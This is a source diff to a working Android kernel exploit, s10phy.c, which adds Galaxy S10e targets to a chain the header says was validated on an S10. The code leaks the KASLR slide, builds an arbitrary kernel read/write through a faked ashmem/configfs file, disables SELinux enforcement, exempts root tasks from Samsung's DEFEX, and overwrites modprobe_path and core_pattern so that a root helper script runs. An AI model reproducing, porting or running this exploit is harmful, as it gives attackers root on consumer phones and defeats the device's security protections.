@@ -1,7 +1,9 @@
 /*
  * s10phy.c - open-source port of the S10 "phy 0 sx" route.
  *
- * Target: Samsung Galaxy S10 SM-G973U1, kernel 4.14.190 (G973U1UEU9IXE1).
+ * Targets (selected at runtime from the kernel release string):
+ *   - Samsung Galaxy S10  SM-G973U1, kernel 4.14.190 (G973U1UEU9IXE1)
+ *   - Samsung Galaxy S10e SM-G970U,  kernel 4.14.190 (G970USQU9IXE2)
  *
  * Flow (from the route description, not from the closed binary):
  *   1. KASLR slide comes from the tracefs oracle (slide.c).
@@ -15,8 +17,9 @@
  *      modprobe_path, trigger a module request, and let the root helper
  *      (/data/local/tmp/m.sh) run.
  *
- * This code builds, but has NOT been run on a device since it was written.
- * The kernel will panic on a bad guess. Test only with a recovery path.
+ * The S10 build was validated on a device. The S10e build uses offsets from
+ * its stock firmware and has not been tested on a phone yet. The kernel will
+ * panic on a bad guess. Test only with a recovery path.
  */
 
 #define _GNU_SOURCE
@@ -47,47 +50,27 @@
 #include <sys/prctl.h>
 #include <linux/perf_event.h>
 #include <linux/futex.h>
+#include "koffsets.h"
+#include "target.h"
 
 /* ------------------------------------------------------------------ */
-/* Kernel offsets (SM-G973U1, 4.14.190-25741239-abG973U1UEU9IXE1)       */
+/* Per-build kernel symbols come from target.c and g_tgt.             */
+/* TASK_* offsets come from koffsets.h (shared core layout).          */
 /* ------------------------------------------------------------------ */
-#define LINK_TEXT_BASE        0xffffff8008080000ULL
-#define DIRECT_BASE           0xffffffc000000000ULL
-
-#define OFF_ASHMEM_IOCTL      0x01046684ULL
-#define OFF_ASHMEM_COMPAT     0x01046edcULL
-#define OFF_ASHMEM_MMAP       0x01046f34ULL
-#define OFF_ASHMEM_OPEN       0x010470a4ULL
-#define OFF_CONFIGFS_READ     0x002be7c4ULL
-#define OFF_CONFIGFS_WRITE    0x002becc4ULL
-#define OFF_NOOP_LLSEEK       0x0020b474ULL
-#define OFF_SELINUX_ENFORCING 0x02dd3ce8ULL  /* direct: 0x02e53ce8 */
-#define OFF_MODPROBE_PATH     0x029b93c0ULL  /* direct: 0x02a393c0 */
-#define OFF_CORE_PATTERN      0x029e6120ULL  /* direct: 0x02a66120 */
-#define OFF_INIT_TASK         0x029a9780ULL  /* direct: 0x02a29780 */
-#define OFF_ROOT_TASK_GROUP   0x02cf4e80ULL
-
-/* Direct-map aliases (slide is added, then DIRECT_BASE is OR-ed in). */
-#define DIR_SELINUX           0x02e53ce8ULL
-#define DIR_MODPROBE          0x02a393c0ULL
-#define DIR_CORE_PATTERN      0x02a66120ULL
-#define DIR_INIT_TASK         0x02a29780ULL
-
-/* struct task_struct / cred offsets used by the helper patch. */
-#define TASK_TASKS_OFF        0x5a8
-#define TASK_COMM_OFF         0x2b8
-#define TASK_CRED_OFF         0x2b0
-#define TASK_DEFEX_FLAG_OFF   0x100
-/* Verified SM-G973U1 task_struct offsets (vmlinux disassembly):
- * comm@0x860 (__set_task_comm), pi_blocked_on@0x948 (rt_mutex_adjust_pi). */
-#define TASK_COMM_S10         0x860
-#define TASK_PI_BLOCKED_ON    0x948
-
+static const s10_target_t *g_tgt;
 static uint64_t g_slide;
-static uint64_t g_text, g_dir;
+static uint64_t g_text;
 
-static inline uint64_t text_addr(uint64_t off) { return g_text + off; }
-static inline uint64_t dir_addr(uint64_t off)  { return DIRECT_BASE | (g_slide + off); }
+static inline uint64_t tgt_off(uint64_t link_addr) {
+    return link_addr - g_tgt->link_text_base;
+}
+static inline uint64_t text_addr(uint64_t link_addr) {
+    return g_text + tgt_off(link_addr);
+}
+/* Direct-map alias: DIRECT_BASE | (slide + image offset + text_offset). */
+static inline uint64_t dir_addr(uint64_t link_addr) {
+    return S10_DIRECT_BASE | (g_slide + tgt_off(link_addr) + 0x80000ULL);
+}
 
 /* ------------------------------------------------------------------ */
 /* Logging                                                             */
@@ -362,7 +345,7 @@ static int scan_ring(struct perf_event_mmap_page *meta, uint8_t *data,
                     if ((v >> 36) == 0xffffffcULL) {
                         if (use_mask && g_dbg_page && *hits < 12)
                             phy_log("[hit] iprel=%llx reg=%d raw=%016llx",
-                                    (unsigned long long)(ip - LINK_TEXT_BASE), reg,
+                                    (unsigned long long)(ip - g_tgt->link_text_base), reg,
                                     (unsigned long long)v);
                         if (use_mask) v &= 0xffffffcffffff000ULL;
                         hash_add(cands, cnts, v);
@@ -421,7 +404,6 @@ static int open_ashmem_fd(void) {
 /* ------------------------------------------------------------------ */
 /* cfg_rw: ASHMEM_SET_NAME ioctl blob + pread/pwrite on hijacked file  */
 /* ------------------------------------------------------------------ */
-#define ASHMEM_SET_NAME _IOW(0x77, 1, char[256])
 
 static int cfg_ioctl(int fd, uint64_t target, size_t len) {
     uint8_t tpl[0x80];
@@ -475,10 +457,11 @@ static int cfg_rw(int fd, uint64_t target, void *buf, size_t len, int is_write) 
 /* ------------------------------------------------------------------ */
 static uint64_t leak_file_ptr(int afd) {
     /* vfs_read: +0x00..+0x47 uses X0, +0x48..+0xef uses X19. */
-    uint64_t w1_lo = LINK_TEXT_BASE + 0x20bad4ULL;
-    uint64_t w1_hi = LINK_TEXT_BASE + 0x20bb1cULL;
-    uint64_t w2_lo = LINK_TEXT_BASE + 0x20bb1cULL;
-    uint64_t w2_hi = LINK_TEXT_BASE + 0x20bbc4ULL;
+    uint64_t tb = g_tgt->link_text_base;
+    uint64_t w1_lo = tb + g_tgt->win_file_w1_lo;
+    uint64_t w1_hi = tb + g_tgt->win_file_w1_hi;
+    uint64_t w2_lo = tb + g_tgt->win_file_w2_lo;
+    uint64_t w2_hi = tb + g_tgt->win_file_w2_hi;
     for (int attempt = 0; attempt < 6; attempt++) {
         uint8_t attr[0x88];
         perf_attr_fill(attr, 40000, 0x40001, 0x7fffffff);
@@ -534,10 +517,11 @@ static uint64_t leak_file_ptr(int afd) {
 /* ------------------------------------------------------------------ */
 static uint64_t leak_vmsplice_page(int afd, uint8_t **out_buf) {
     (void)afd;
-    uint64_t w1_lo = LINK_TEXT_BASE + 0x4e1f7cULL;  /* copy_page_to_iter */
-    uint64_t w1_hi = LINK_TEXT_BASE + 0x4e234cULL;
-    uint64_t w2_lo = LINK_TEXT_BASE + 0x1700880ULL; /* rb_insert_color+0x1c */
-    uint64_t w2_hi = LINK_TEXT_BASE + 0x1700aa4ULL;
+    uint64_t tb = g_tgt->link_text_base;
+    uint64_t w1_lo = tb + g_tgt->win_page_w1_lo;  /* copy_page_to_iter */
+    uint64_t w1_hi = tb + g_tgt->win_page_w1_hi;
+    uint64_t w2_lo = tb + g_tgt->win_page_rb_lo;  /* rb_insert_color+0x1c */
+    uint64_t w2_hi = tb + g_tgt->win_page_rb_hi;
     uint8_t *tmp = mmap(NULL, 0x2000, PROT_READ | PROT_WRITE,
                         MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
     if (tmp == MAP_FAILED) return 0;
@@ -653,49 +637,11 @@ static int write_file_ro(const char *path, const char *data, size_t len, mode_t 
     return r == (ssize_t)len ? 0 : -1;
 }
 
-static int defex_patch_comm(int afd, const char *name) {
-    int count = 0;
-    uint64_t head = dir_addr(DIR_INIT_TASK) + TASK_TASKS_OFF;
-    uint64_t cur = 0;
-    if (!cfg_rw(afd, head, &cur, 8, 0)) return 0;
-    for (int i = 0; i < 0x1000; i++) {
-        if (cur == head || !ptr_like(cur)) break;
-        uint64_t task = cur - TASK_TASKS_OFF;
-        char comm[17];
-        memset(comm, 0, sizeof(comm));
-        if (cfg_rw(afd, task + TASK_COMM_OFF, comm, 16, 0) &&
-            strcmp(comm, name) == 0) {
-            uint64_t cred = 0;
-            uint32_t uid = 0xffffffffu;
-            if (cfg_rw(afd, task + TASK_CRED_OFF, &cred, 8, 0) && ptr_like(cred)) {
-                cfg_rw(afd, cred + 4, &uid, 4, 0);
-            }
-            if (uid == 0) {
-                uint32_t one = 1;
-                int wr = cfg_rw(afd, task + TASK_DEFEX_FLAG_OFF, &one, 4, 1);
-                if (wr) count++;
-                phy_log("[defex] %s task=%016llx uid=%u write=%d",
-                        name, (unsigned long long)task, uid, wr);
-            }
-        }
-        uint64_t next = 0;
-        if (!cfg_rw(afd, cur, &next, 8, 0)) break;
-        cur = next;
-    }
-    return count;
-}
-
 /* The fire leaves the w thread's pi_blocked_on pointing at the crafted
  * waiter on its kernel stack. Any later PI walk (for example, suspend
  * freezing the blocked o/t futex waiters) follows that pointer into the
  * fake page and panics in rb_erase_cached. Clear pi_blocked_on on all
  * tasks with our comm once the fire is done. */
-/* Thread offsets for the S10 4.14 task_struct:
- * signal@0x890, signal->thread_head@+0x10, task->thread_node@0x768. */
-#define TASK_SIGNAL_OFF       0x890
-#define SIGNAL_THREAD_HEAD    0x10
-#define TASK_THREAD_NODE_OFF  0x768
-
 static int clear_thread_list(int afd, uint64_t leader, const char *want_comm) {
     uint64_t sig = 0;
     if (!cfg_rw(afd, leader + TASK_SIGNAL_OFF, &sig, 8, 0) || !ptr_like(sig)) {
@@ -703,7 +649,7 @@ static int clear_thread_list(int afd, uint64_t leader, const char *want_comm) {
                 (unsigned long long)leader, (unsigned long long)sig);
         return 0;
     }
-    uint64_t head = sig + SIGNAL_THREAD_HEAD;
+    uint64_t head = sig + TASK_SIGNAL_THREAD_HEAD_OFF;
     uint64_t entry = 0;
     if (!cfg_rw(afd, head, &entry, 8, 0)) return 0;
     int n = 0;
@@ -712,16 +658,16 @@ static int clear_thread_list(int afd, uint64_t leader, const char *want_comm) {
         uint64_t task = entry - TASK_THREAD_NODE_OFF;
         char comm[17];
         memset(comm, 0, sizeof(comm));
-        if (cfg_rw(afd, task + TASK_COMM_S10, comm, 16, 0) &&
+        if (cfg_rw(afd, task + TASK_COMM_OFF, comm, 16, 0) &&
             strcmp(comm, want_comm) == 0) {
             uint64_t blocked = 0;
-            cfg_rw(afd, task + TASK_PI_BLOCKED_ON, &blocked, 8, 0);
+            cfg_rw(afd, task + TASK_PI_BLOCKED_ON_OFF, &blocked, 8, 0);
             uint64_t zero = 0;
             int wr = 0;
             if (blocked != 0)
-                wr = cfg_rw(afd, task + TASK_PI_BLOCKED_ON, &zero, 8, 1);
+                wr = cfg_rw(afd, task + TASK_PI_BLOCKED_ON_OFF, &zero, 8, 1);
             uint64_t after = 1;
-            cfg_rw(afd, task + TASK_PI_BLOCKED_ON, &after, 8, 0);
+            cfg_rw(afd, task + TASK_PI_BLOCKED_ON_OFF, &after, 8, 0);
             phy_log("[fix] thread=%016llx comm=%s pi_blocked_on=%016llx wr=%d now=%016llx",
                     (unsigned long long)task, comm,
                     (unsigned long long)blocked, wr,
@@ -736,7 +682,7 @@ static int clear_thread_list(int afd, uint64_t leader, const char *want_comm) {
 }
 
 static int clear_pi_blocked_on(int afd, const char *want_comm) {
-    uint64_t head = dir_addr(DIR_INIT_TASK) + TASK_TASKS_OFF;
+    uint64_t head = dir_addr(g_tgt->link_init_task) + TASK_TASKS_OFF;
     uint64_t cur = 0;
     if (!cfg_rw(afd, head, &cur, 8, 0)) return 0;
     for (int i = 0; i < 0x2000; i++) {
@@ -744,7 +690,7 @@ static int clear_pi_blocked_on(int afd, const char *want_comm) {
         uint64_t task = cur - TASK_TASKS_OFF;
         char comm[17];
         memset(comm, 0, sizeof(comm));
-        if (cfg_rw(afd, task + TASK_COMM_S10, comm, 16, 0) &&
+        if (cfg_rw(afd, task + TASK_COMM_OFF, comm, 16, 0) &&
             strcmp(comm, want_comm) == 0) {
             phy_log("[fix] leader task=%016llx comm=%s",
                     (unsigned long long)task, comm);
@@ -756,6 +702,40 @@ static int clear_pi_blocked_on(int afd, const char *want_comm) {
     }
     phy_log("[fix] leader comm=%s not found", want_comm);
     return 0;
+}
+
+/* Mark uid-0 shell/toybox tasks as DEFEX-exempt. task_defex_enforce
+ * checks [task+0x6a8] == 1 and returns early when set. */
+static int defex_patch_comm(int afd, const char *name) {
+    int count = 0;
+    uint64_t head = dir_addr(g_tgt->link_init_task) + TASK_TASKS_OFF;
+    uint64_t cur = 0;
+    if (!cfg_rw(afd, head, &cur, 8, 0)) return 0;
+    for (int i = 0; i < 0x1000; i++) {
+        if (cur == head || !ptr_like(cur)) break;
+        uint64_t task = cur - TASK_TASKS_OFF;
+        char comm[17];
+        memset(comm, 0, sizeof(comm));
+        if (cfg_rw(afd, task + TASK_COMM_OFF, comm, 16, 0) &&
+            strcmp(comm, name) == 0) {
+            uint64_t cred = 0;
+            uint32_t uid = 0xffffffffu;
+            if (cfg_rw(afd, task + TASK_CRED_OFF, &cred, 8, 0) && ptr_like(cred)) {
+                cfg_rw(afd, cred + CRED_UID_OFF, &uid, 4, 0);
+            }
+            if (uid == 0) {
+                uint32_t one = 1;
+                int wr = cfg_rw(afd, task + TASK_DEFEX_FLAG_OFF, &one, 4, 1);
+                if (wr) count++;
+                phy_log("[defex] %s task=%016llx uid=%u write=%d",
+                        name, (unsigned long long)task, uid, wr);
+            }
+        }
+        uint64_t next = 0;
+        if (!cfg_rw(afd, cur, &next, 8, 0)) break;
+        cur = next;
+    }
+    return count;
 }
 
 static int trigger_modprobe(void) {
@@ -789,7 +769,7 @@ static pid_t trigger_core_pattern(void) {
 
 static void install_root_new(int afd) {
     uint8_t zero = 0, readback = 0xee;
-    uint64_t enforcing = dir_addr(DIR_SELINUX);
+    uint64_t enforcing = dir_addr(g_tgt->link_selinux_enforcing);
     int w = cfg_rw(afd, enforcing, &zero, 1, 1);
     cfg_rw(afd, enforcing, &readback, 1, 0);
     phy_log("[root] selinux_enforcing write=%d now=%u", w, readback);
@@ -802,7 +782,7 @@ static void install_root_new(int afd) {
     char mp[0x100];
     memset(mp, 0, sizeof(mp));
     strcpy(mp, "/data/local/tmp/m.sh");
-    uint64_t modprobe = dir_addr(DIR_MODPROBE);
+    uint64_t modprobe = dir_addr(g_tgt->link_modprobe_path);
     w = cfg_rw(afd, modprobe, mp, sizeof(mp), 1);
     char chk[0x40];
     memset(chk, 0, sizeof(chk));
@@ -817,7 +797,7 @@ static void install_root_new(int afd) {
         char cp[0x80];
         memset(cp, 0, sizeof(cp));
         strcpy(cp, "|/vendor/bin/toybox_vendor env /system/bin/sh /data/local/tmp/m.sh");
-        uint64_t corep = dir_addr(DIR_CORE_PATTERN);
+        uint64_t corep = dir_addr(g_tgt->link_core_pattern);
         w = cfg_rw(afd, corep, cp, sizeof(cp), 1);
         cfg_rw(afd, corep, chk, 0x3f, 0);
         phy_log("[root] core_pattern write=%d now=%s", w, chk);
@@ -869,12 +849,14 @@ static void install_root_new(int afd) {
 /* ------------------------------------------------------------------ */
 /* Main route                                                          */
 /* ------------------------------------------------------------------ */
-int run_s10_phy(uint64_t slide) {
+int run_s10_phy(uint64_t slide, const s10_target_t *tgt) {
+    if (!tgt) return 2;
+    g_tgt = tgt;
     g_logfd = open("/data/local/tmp/phy_prog.log", O_WRONLY | O_CREAT | O_TRUNC | O_SYNC | O_CLOEXEC, 0666);
     g_slide = slide;
-    g_text = LINK_TEXT_BASE + slide;
-    g_dir = DIRECT_BASE | slide;
-    phy_log("[phy] start slide=%llx", (unsigned long long)slide);
+    g_text = tgt->link_text_base + slide;
+    phy_log("[phy] start target=%s build=%s slide=%llx",
+            tgt->model, tgt->build, (unsigned long long)slide);
 
     cpu_set_t set;
     CPU_ZERO(&set);
@@ -930,11 +912,11 @@ int run_s10_phy(uint64_t slide) {
         *(uint64_t *)(p + 0x1f) = 0;                    /* owner */
         *(uint64_t *)(p + 0x27) = 0;                    /* llseek */
         *(uint64_t *)(p + 0x2f) = 0;                    /* read (patched later) */
-        *(uint64_t *)(p + 0x37) = text_addr(OFF_CONFIGFS_WRITE); /* write */
-        *(uint64_t *)(p + 0x67) = text_addr(OFF_ASHMEM_IOCTL);
-        *(uint64_t *)(p + 0x6f) = text_addr(OFF_ASHMEM_COMPAT);
-        *(uint64_t *)(p + 0x77) = text_addr(OFF_ASHMEM_MMAP);
-        *(uint64_t *)(p + 0x7f) = text_addr(OFF_ASHMEM_OPEN);
+        *(uint64_t *)(p + 0x37) = text_addr(g_tgt->link_configfs_write_bin_file); /* write */
+        *(uint64_t *)(p + 0x67) = text_addr(g_tgt->link_ashmem_ioctl);
+        *(uint64_t *)(p + 0x6f) = text_addr(g_tgt->link_ashmem_compat_ioctl);
+        *(uint64_t *)(p + 0x77) = text_addr(g_tgt->link_ashmem_mmap);
+        *(uint64_t *)(p + 0x7f) = text_addr(g_tgt->link_ashmem_open);
         *(uint64_t *)(p + 0x87) = 0;                    /* flush */
         *(uint64_t *)(p + 0x8f) = 0;                    /* release */
     }
@@ -1111,7 +1093,7 @@ int run_s10_phy(uint64_t slide) {
 
     /* Install configfs_read_file at fake fops read slot (page+0x2f),
      * then clear the owner word (page+0x1f). */
-    uint64_t cfg_read = text_addr(OFF_CONFIGFS_READ);
+    uint64_t cfg_read = text_addr(g_tgt->link_configfs_read_file);
     int read_ok = cfg_rw(dupfd, g_page_kptr + 0x2f, &cfg_read, 8, 1);
     uint64_t zero64 = 0;
     int owner_ok = cfg_rw(dupfd, g_page_kptr + 0x1f, &zero64, 8, 1);
@@ -1122,10 +1104,10 @@ int run_s10_phy(uint64_t slide) {
     }
 
     /* Read init_task.comm, tasks list, and selinux_enforcing. */
-    uint64_t init_task = dir_addr(DIR_INIT_TASK);
+    uint64_t init_task = dir_addr(g_tgt->link_init_task);
     char comm[17];
     memset(comm, 0, sizeof(comm));
-    int cr1 = cfg_rw(dupfd, init_task + 0x860, comm, 0x10, 0);
+    int cr1 = cfg_rw(dupfd, init_task + TASK_COMM_OFF, comm, 0x10, 0);
     if (cr1) comm[16] = 0;
     uint64_t next = 0, prev = 0;
     cfg_rw(dupfd, init_task + TASK_TASKS_OFF, &next, 8, 0);
@@ -1135,7 +1117,7 @@ int run_s10_phy(uint64_t slide) {
             (unsigned long long)next, (unsigned long long)prev);
 
     uint8_t enf = 0xff;
-    int er = cfg_rw(dupfd, dir_addr(DIR_SELINUX), &enf, 1, 0);
+    int er = cfg_rw(dupfd, dir_addr(g_tgt->link_selinux_enforcing), &enf, 1, 0);
     phy_log("[phy] enforcing=%u (rc=%d)", (unsigned)enf, er);
 
     /* Drop the dangling PI-futex pointer left by the fire before any
